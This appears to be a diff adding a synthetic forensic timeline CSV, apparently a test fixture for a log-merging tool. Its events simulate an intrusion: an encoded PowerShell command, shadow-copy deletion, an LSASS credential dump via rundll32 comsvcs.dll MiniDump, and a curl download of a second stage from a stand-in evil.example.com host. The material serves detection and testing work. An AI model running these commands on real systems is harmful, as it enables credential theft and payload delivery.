@@ -1,0 +1,9 @@
+timestamp,epoch,source,kind,summary,uid,id.orig_h,id.orig_p,id.resp_h,id.resp_p,proto,Filename,User,Action,Image,CommandLine,EventID,Computer,NewProcessName,audit.type,raw
+2026-12-27T10:00:01+00:00,1798365601.0,conn.log,zeek,"{'uid': 'C1', 'id.orig_h': '10.0.0.5', 'id.orig_p': '50000', 'id.resp_h': '203.0.113.99', 'id.resp_p': '443', 'proto': 'tcp'}",C1,10.0.0.5,50000,203.0.113.99,443,tcp,,,,,,,,,,
+2026-12-27T10:00:01+00:00,1798365601.0,mft.csv,csv,alice,,,,,,,payload.bin,alice,create,,,,,,,
+2026-12-27T10:00:02+00:00,1798365602.0,sysmon.jsonl,jsonl,C:\Windows\System32\powershell.exe | powershell -NoP -enc SQBFAFgA | CORP\bob,,,,,,,,CORP\bob,,C:\Windows\System32\powershell.exe,powershell -NoP -enc SQBFAFgA,,,,,
+2026-12-27T10:00:03+00:00,1798365603.0,mft.csv,csv,bob,,,,,,,shadow_copy_delete,bob,execute,,,,,,,
+2026-12-27T10:00:04+00:00,1798365604.0,sysmon.jsonl,jsonl,"C:\Windows\System32\rundll32.exe | rundll32 comsvcs.dll, MiniDump 624 C:\Temp\lsass.dmp full | CORP\bob",,,,,,,,CORP\bob,,C:\Windows\System32\rundll32.exe,"rundll32 comsvcs.dll, MiniDump 624 C:\Temp\lsass.dmp full",,,,,
+2026-12-27T10:00:05+00:00,1798365605.0,events.xml,evtx,4688 | HOST01 | C:\Windows\System32\powershell.exe | powershell -enc SQBFAFgA,,,,,,,,,,,powershell -enc SQBFAFgA,4688,HOST01,C:\Windows\System32\powershell.exe,,
+2026-12-27T10:00:06.123000+00:00,1798365606.123,audit.log,auditd,"argc=2 a0=""curl"" a1=""http://evil.example.com/stage2""",,,,,,,,,,,,,,,EXECVE,"type=EXECVE msg=audit(1798365606.123:42): argc=2 a0=""curl"" a1=""http://evil.example.com/stage2"""
+,,audit.log,syslog,Failed password for invalid user admin from 203.0.113.99,,,,,,,,,,,,,,,,Dec 27 10:00:07 host sshd[123]: Failed password for invalid user admin from 203.0.113.99
